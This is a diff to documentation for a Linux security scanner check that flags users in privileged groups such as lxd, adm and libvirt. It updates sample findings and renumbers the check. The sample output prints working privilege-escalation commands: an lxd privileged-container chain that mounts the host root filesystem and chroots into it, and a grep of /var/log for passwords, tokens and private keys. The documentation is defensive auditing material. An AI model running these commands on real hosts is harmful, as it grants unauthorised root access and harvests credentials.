@@ -1,4 +1,4 @@
-# T-15 — Privileged group membership
+# T-14 — Privileged group membership
 
 ATT&CK: TA0004. Package: `checks/pkg/groupprivesc`.
 
@@ -67,63 +67,74 @@ Assumed: `/etc/group` has `lxd:x:110:bob` and `adm:x:4:syslog,carol`; `bob` and
 `carol` are ordinary login users not in `sudo`/`wheel`; `syslog` is the stock
 non-login daemon account.
 ```
-[+] T-15 - Privileged group membership (lxd/lxc, disk, adm, shadow, video)
+[+] T-14 - Privileged group membership (lxd/lxc, disk, libvirt, incus-admin, microk8s, adm, shadow, …)
 [!] /etc/group account bob is in the lxd group
       severity: CRITICAL
       effect: launch a privileged container that maps the host root filesystem, then chroot into it
       who:    user bob -> root
-      abuse:  lxc image import alpine.tar.gz --alias a; lxc init a p -c security.privileged=true; lxc config device add p host disk source=/ path=/mnt/root recursive=true; lxc start p; lxc exec p -- chroot /mnt/root sh
+      abuse:  remove bob from the lxd group
+      exploit:  lxc image import alpine.tar.gz --alias a; lxc init a p -c security.privileged=true; lxc config device add p host disk source=/ path=/mnt/root recursive=true; lxc start p; lxc exec p -- chroot /mnt/root sh
 [!] /etc/group account carol is in the adm group
       severity: MEDIUM
       effect: read auth.log, syslog and other root-only logs, which routinely leak credentials and tokens
       who:    user carol -> the contents of the restricted system logs
-      abuse:  grep -rIE 'pass(word)?=|secret|token|BEGIN (RSA|OPENSSH) PRIVATE KEY' /var/log 2>/dev/null
+      abuse:  remove carol from the adm group
+      exploit:  grep -rIE 'pass(word)?=|secret|token|BEGIN (RSA|OPENSSH) PRIVATE KEY' /var/log 2>/dev/null
 ```
 `syslog` is not reported (vendor default).
 
-A daemon-group member renders the same way, with a confirm-and-fix command in place of
-an abuse line. For `libvirt:x:120:dave` with `/run/libvirt/libvirt-sock` present:
+A daemon-group member renders the same way — `abuse:` removes the membership, `confirm:` is
+`id <user>`, and the `exploit:` line carries the daemon's access command (for these groups a
+confirm-and-fix hint rather than a destructive payload). For `libvirt:x:120:dave` with `/run/libvirt/libvirt-sock` present:
 ```
 [!] /etc/group account dave is in the libvirt group
       severity: CRITICAL
       effect: control the system libvirt daemon, which runs as root and can attach host devices and paths to a VM
       who:    user dave -> root
-      abuse:  virsh -c qemu:///system list --all   # confirm access; fix: gpasswd -d <user> libvirt
+      abuse:  remove dave from the libvirt group
+      confirm:  id dave   # expect the libvirt group in the list
+      exploit:  virsh -c qemu:///system list --all   # confirm access; fix: gpasswd -d <user> libvirt
 ```
 `incus-admin` prints `incus list   # confirm access; fix: gpasswd -d <user> incus-admin`
 and `microk8s` prints `microk8s kubectl get nodes   # confirm access; fix: gpasswd -d <user> microk8s`.
 
 Summary line (coloured CRITICAL):
 ```
-true   T-15   Privileged group membership (lxd/lxc, disk, adm, shadow, video)
+true   T-14   Privileged group membership (lxd/lxc, disk, libvirt, incus-admin, microk8s, adm, shadow, …)
 ```
 Confirmed findings:
 ```
-  T-15 /etc/group account bob is in the lxd group -> launch a privileged container that maps the host root filesystem, then chroot into it
-  T-15 severity: CRITICAL
-  T-15 who:     user bob -> root
-  T-15 abuse:   lxc image import alpine.tar.gz --alias a; lxc init a p -c security.privileged=true; lxc config device add p host disk source=/ path=/mnt/root recursive=true; lxc start p; lxc exec p -- chroot /mnt/root sh
-  T-15 /etc/group account carol is in the adm group -> read auth.log, syslog and other root-only logs, which routinely leak credentials and tokens
-  T-15 severity: MEDIUM
-  T-15 who:     user carol -> the contents of the restricted system logs
-  T-15 abuse:   grep -rIE 'pass(word)?=|secret|token|BEGIN (RSA|OPENSSH) PRIVATE KEY' /var/log 2>/dev/null
-       see docs/T-15-privileged-groups.md
+  T-14 /etc/group account bob is in the lxd group -> launch a privileged container that maps the host root filesystem, then chroot into it
+  T-14 severity: CRITICAL
+  T-14 who:     user bob -> root
+  T-14 abuse:   remove bob from the lxd group
+  T-14 exploit:  lxc image import alpine.tar.gz --alias a; lxc init a p -c security.privileged=true; lxc config device add p host disk source=/ path=/mnt/root recursive=true; lxc start p; lxc exec p -- chroot /mnt/root sh
+  T-14 /etc/group account carol is in the adm group -> read auth.log, syslog and other root-only logs, which routinely leak credentials and tokens
+  T-14 severity: MEDIUM
+  T-14 who:     user carol -> the contents of the restricted system logs
+  T-14 abuse:   remove carol from the adm group
+  T-14 exploit:  grep -rIE 'pass(word)?=|secret|token|BEGIN (RSA|OPENSSH) PRIVATE KEY' /var/log 2>/dev/null
+       see docs/T-14-privileged-groups.md
 ```
 
 ### Clean
 Only admin users, vendor defaults, or `staff` members on a host with `0755 root:root`
 `/usr/local`:
 ```
-[+] T-15 - Privileged group membership (lxd/lxc, disk, adm, shadow, video)
+[+] T-14 - Privileged group membership (lxd/lxc, disk, libvirt, incus-admin, microk8s, adm, shadow, …)
 ```
 ```
-false  T-15   Privileged group membership (lxd/lxc, disk, adm, shadow, video)
+false  T-14   Privileged group membership (lxd/lxc, disk, libvirt, incus-admin, microk8s, adm, shadow, …)
 ```
 
 ### Error
 This check never returns `probe.Unavailable`. `error` only appears on a panic.
 
 ## Confirm by hand
+
+The scanner prints a per-finding `confirm:` line: `id <user>` — the dangerous group should appear
+in the output. The precondition is the membership, not the mode of `/etc/group`.
+
 `id <user>`; `getent group lxd lxc disk staff kmem adm shadow ssl-cert systemd-journal video libvirt incus-admin microk8s`;
 `ls -ld /usr/local/bin /usr/local/lib /usr/local/sbin` (for `staff`);
 `ls -l /run/libvirt/libvirt-sock /run/incus/unix.socket /var/lib/incus/unix.socket /snap/bin/microk8s` (daemon groups).
@@ -223,7 +234,7 @@ them; treat `libvirt` and `microk8s` membership as administrator access. Treat
 - The path is always `/etc/group`, even when membership comes from a primary GID in
   `/etc/passwd`.
 - `staff` is confirmed only by a directory that is group-writable **and** group `staff`;
-  other ways `/usr/local` could be writable are T-16's concern.
+  other ways `/usr/local` could be writable are T-15's concern.
 - Membership comes from local files only (no LDAP/SSSD/NIS).
 - Groups not in the table are not checked.
 - The daemon-group gate checks that the software is installed, not that the daemon is
